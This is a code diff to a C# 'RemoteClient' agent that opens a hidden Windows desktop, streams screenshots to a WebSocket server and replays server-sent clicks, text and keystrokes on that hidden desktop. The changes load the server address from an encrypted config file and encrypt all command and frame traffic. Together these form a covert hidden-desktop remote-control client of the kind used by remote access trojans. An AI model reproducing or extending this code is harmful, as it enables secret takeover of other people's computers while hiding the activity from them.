@@ -7,11 +7,15 @@ using System.Runtime.InteropServices;
 using System.Text;
 using System.Threading;
 using System.Threading.Tasks;
+using RemoteShared;
 
 namespace RemoteClient
 {
     class Program
     {
+        [DllImport("user32.dll")]
+        static extern bool SetProcessDPIAware();
+
         [DllImport("user32.dll", SetLastError = true)]
         static extern IntPtr CreateDesktop(string lpszDesktop, IntPtr lpszDevice, IntPtr pDevmode, int dwFlags, uint dwDesiredAccess, IntPtr lpsa);
 
@@ -77,10 +81,22 @@ namespace RemoteClient
         static IntPtr _mainHwnd = IntPtr.Zero;
         static IntPtr _inputHwnd = IntPtr.Zero;
         static ClientWebSocket _ws = new ClientWebSocket();
+        static ClientConfig _config;
 
         static void Main(string[] args)
         {
-            string serverUrl = args.Length > 0 ? args[0] : "ws://127.0.0.1:8080/ws/agent";
+            SetProcessDPIAware();
+
+            string configPath = Path.Combine(AppDomain.CurrentDomain.BaseDirectory, "config.dat");
+            if (!File.Exists(configPath))
+            {
+                Console.WriteLine("[오류] config.dat 파일이 없습니다. 서버에서 생성 후 같은 폴더에 배치하세요.");
+                return;
+            }
+
+            _config = CryptoHelper.DecryptConfigFile(configPath);
+            string serverUrl = $"ws://{_config.ServerIp}:{_config.ServerPort}/ws/agent";
+
             string desktopName = "Win48HiddenDesktop";
             _hDesktop = CreateDesktop(desktopName, IntPtr.Zero, IntPtr.Zero, 0, GENERIC_ALL, IntPtr.Zero);
 
@@ -94,18 +110,22 @@ namespace RemoteClient
         static async Task ConnectAndRunAsync(string serverUrl)
         {
             await _ws.ConnectAsync(new Uri(serverUrl), CancellationToken.None);
-            Console.WriteLine("서버 연결 성공: " + serverUrl);
+            Console.WriteLine("암호화 서버 연결 성공: " + serverUrl);
 
             Thread captureThread = new Thread(CaptureLoop) { IsBackground = true };
             captureThread.Start();
 
-            byte[] buffer = new byte[4096];
+            byte[] buffer = new byte[16384];
             while (_ws.State == WebSocketState.Open)
             {
                 var result = await _ws.ReceiveAsync(new ArraySegment<byte>(buffer), CancellationToken.None);
                 if (result.MessageType == WebSocketMessageType.Close) break;
 
-                string cmd = Encoding.UTF8.GetString(buffer, 0, result.Count);
+                byte[] cipherCmd = new byte[result.Count];
+                Array.Copy(buffer, 0, cipherCmd, 0, result.Count);
+
+                byte[] plainBytes = CryptoHelper.DecryptPacket(cipherCmd, _config.SessionKey);
+                string cmd = Encoding.UTF8.GetString(plainBytes);
                 ProcessCommand(cmd);
             }
         }
@@ -168,8 +188,8 @@ namespace RemoteClient
                             using (MemoryStream ms = new MemoryStream())
                             {
                                 bmp.Save(ms, ImageFormat.Jpeg);
-                                byte[] data = ms.ToArray();
-                                _ws.SendAsync(new ArraySegment<byte>(data), WebSocketMessageType.Binary, true, CancellationToken.None).Wait();
+                                byte[] encryptedFrame = CryptoHelper.EncryptPacket(ms.ToArray(), _config.SessionKey);
+                                _ws.SendAsync(new ArraySegment<byte>(encryptedFrame), WebSocketMessageType.Binary, true, CancellationToken.None).Wait();
                             }
                         }
                     }
@@ -180,29 +200,51 @@ namespace RemoteClient
 
         static void ProcessCommand(string cmd)
         {
-            IntPtr target = _inputHwnd != IntPtr.Zero ? _inputHwnd : _mainHwnd;
-            if (target == IntPtr.Zero) return;
+            if (_mainHwnd == IntPtr.Zero) return;
 
             string[] parts = cmd.Split(new[] { '|' }, 3);
-            PostMessage(target, WM_ACTIVATE, (IntPtr)1, IntPtr.Zero);
 
             if (parts[0] == "CLICK" && parts.Length == 3)
             {
-                int x = int.Parse(parts[1]);
-                int y = int.Parse(parts[2]);
-                IntPtr lParam = (IntPtr)((y << 16) | (x & 0xFFFF));
+                int rawX = int.Parse(parts[1]);
+                int rawY = int.Parse(parts[2]);
+
+                GetWindowRect(_mainHwnd, out RECT mainRect);
+                IntPtr target = _mainHwnd;
+                int adjX = rawX;
+                int adjY = rawY;
+
+                if (_inputHwnd != IntPtr.Zero && GetWindowRect(_inputHwnd, out RECT renderRect))
+                {
+                    int offsetX = renderRect.Left - mainRect.Left;
+                    int offsetY = renderRect.Top - mainRect.Top;
+
+                    if (rawX >= offsetX && rawY >= offsetY)
+                    {
+                        target = _inputHwnd;
+                        adjX = rawX - offsetX;
+                        adjY = rawY - offsetY;
+                    }
+                }
+
+                IntPtr lParam = (IntPtr)((adjY << 16) | (adjX & 0xFFFF));
+                PostMessage(target, WM_ACTIVATE, (IntPtr)1, IntPtr.Zero);
                 PostMessage(target, WM_LBUTTONDOWN, (IntPtr)1, lParam);
                 Thread.Sleep(20);
                 PostMessage(target, WM_LBUTTONUP, IntPtr.Zero, lParam);
             }
             else if (parts[0] == "TEXT" && parts.Length >= 2)
             {
+                IntPtr target = _inputHwnd != IntPtr.Zero ? _inputHwnd : _mainHwnd;
+                PostMessage(target, WM_ACTIVATE, (IntPtr)1, IntPtr.Zero);
                 foreach (char c in parts[1])
                     PostMessage(target, WM_CHAR, (IntPtr)c, IntPtr.Zero);
             }
             else if (parts[0] == "KEY" && parts.Length == 2)
             {
+                IntPtr target = _inputHwnd != IntPtr.Zero ? _inputHwnd : _mainHwnd;
                 int vk = int.Parse(parts[1]);
+                PostMessage(target, WM_ACTIVATE, (IntPtr)1, IntPtr.Zero);
                 PostMessage(target, WM_KEYDOWN, (IntPtr)vk, IntPtr.Zero);
                 PostMessage(target, WM_KEYUP, (IntPtr)vk, IntPtr.Zero);
             }
